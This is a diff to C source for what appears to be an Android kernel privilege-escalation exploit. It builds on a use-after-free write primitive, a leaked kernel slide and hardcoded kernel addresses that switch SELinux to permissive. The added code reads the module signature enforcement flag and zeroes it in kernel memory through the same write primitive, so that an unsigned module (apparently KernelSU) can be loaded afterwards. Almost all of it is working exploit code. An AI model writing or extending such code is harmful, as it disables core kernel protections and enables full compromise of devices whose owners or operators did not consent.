@@ -58,6 +58,9 @@
 #define CRED_TRY_LAST    0
 #define AVC_LINK         0xffffffc08022c23cULL
 #define SELINUX_LINK     0xffffffc08299a6f0ULL
+#ifndef SIG_ENFORCE_LINK
+#define SIG_ENFORCE_LINK 0ULL
+#endif
 
 /* BRM 125 struct input_dev (BTF + disassembly of input_event/dispose). */
 #define DEV_EVBIT        0x28
@@ -536,6 +539,52 @@ static int direct_uaf_write(uint64_t target, int syn_zero) {
     return direct_uaf_write_n(target, syn_zero, 32);
 }
 
+/* /sys/module/module/parameters/sig_enforce is readable by shell; it is
+ * "Y" when CONFIG_MODULE_SIG_FORCE=y (or set from the command line). */
+static int sig_enforce_now(void) {
+    char b[16];
+    int f = open("/sys/module/module/parameters/sig_enforce",
+                 O_RDONLY | O_CLOEXEC);
+    if (f < 0) return -1;
+    int n = (int)read(f, b, sizeof(b) - 1);
+    close(f);
+    if (n <= 0) return -1;
+    b[n] = 0;
+    if (b[0] == 'Y' || b[0] == 'y' || b[0] == '1') return 1;
+    if (b[0] == 'N' || b[0] == 'n' || b[0] == '0') return 0;
+    return -1;
+}
+
+/* CONFIG_MODULE_SIG_FORCE exposes sig_enforce as a bool_enable_only parameter,
+ * so writing "0" through sysfs is rejected.  Zero it with the same 8-byte UAF
+ * write used for selinux_state; this runs after SELinux is permissive and
+ * before the child calls finit_module(). */
+static int clear_module_sig_enforce(uint64_t slide) {
+    int en = sig_enforce_now();
+    if (en < 0) {
+        P("[*] module sig_enforce unavailable\n");
+        return 0;
+    }
+    P("[*] module sig_enforce=%d\n", en);
+    if (en == 0) return 0;
+    if (SIG_ENFORCE_LINK == 0ULL) {
+        P("[-] module signature enforcement is enabled but this kernel has no SIG_ENFORCE_LINK\n");
+        return -1;
+    }
+    for (int t = 0; t < 4; t++) {
+        (void)direct_uaf_write(slide + SIG_ENFORCE_LINK, 1);
+        usleep(20000);
+        int now = sig_enforce_now();
+        P("[*] sig_enforce zero %d now=%d\n", t + 1, now);
+        if (now == 0) {
+            P("[+] module sig_enforce cleared\n");
+            return 0;
+        }
+    }
+    P("[-] failed to clear module sig_enforce\n");
+    return -1;
+}
+
 static uint64_t find_avc_node(const unsigned char *buf, size_t used, int pid) {
     uint64_t last = 0;
     for (size_t i = 4; i + 32 <= used; i++) {
@@ -592,6 +641,7 @@ static int loadksu_main(void) {
     P("=== LOADKSU uid=%u euid=%u fsuid=%u enforce=%u ===\n",
       (unsigned)getuid(), (unsigned)geteuid(), child_fsuid(),
       selinux_enforce_now());
+    P("[ksu] sig_enforce=%d\n", sig_enforce_now());
     {
         uint64_t cap[2] = { 0, 0 };
         if (read_caps(cap) == 0)
@@ -935,6 +985,10 @@ int main(int argc, char **argv) {
     P("[*] uid=%u euid=%u gid=%u\n", (unsigned)getuid(),
       (unsigned)geteuid(), (unsigned)getgid());
     P("[*] selinux=%s\n", "Enforcing?");
+    if (sig_enforce_now() == 1 && SIG_ENFORCE_LINK == 0ULL) {
+        P("[-] module signature enforcement is enabled but this kernel has no SIG_ENFORCE_LINK\n");
+        return 1;
+    }
 
     uint64_t slide = leak_slide();
     if (!slide) {
@@ -1135,7 +1189,15 @@ int main(int argc, char **argv) {
             }
             caps_ok = eff_ok && bnd_ok;
         }
-        P("[+] avc: permissive window open; releasing loadksu\n");
+        P("[+] avc: permissive window open\n");
+        if (clear_module_sig_enforce(slide) != 0) {
+            P("[-] aborting module load: module sig_enforce still enabled\n");
+            (void)write(go, "Q", 1);
+            close(go); close(st);
+            waitpid(child, NULL, 0);
+            return 1;
+        }
+        P("[+] releasing loadksu\n");
         (void)write(go, "L", 1);
         for (int i = 0; i < 120; i++) {
             int ws = 0;
